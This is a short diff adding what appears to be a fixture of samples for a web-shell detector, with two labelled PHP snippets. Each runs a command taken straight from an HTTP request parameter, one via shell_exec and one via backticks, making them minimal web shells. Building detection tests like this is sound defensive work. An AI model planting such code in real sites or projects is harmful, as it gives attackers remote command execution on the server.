@@ -1,0 +1,9 @@
+--- detect: two-step-command.php
+<?php
+$c = isset($_POST['c']) ? $_POST['c'] : '';
+echo shell_exec($c);
+--- detect: two-step-backtick.php
+<?php
+$cmd = trim($_REQUEST['x']);
+$out = `$cmd`;
+--- end
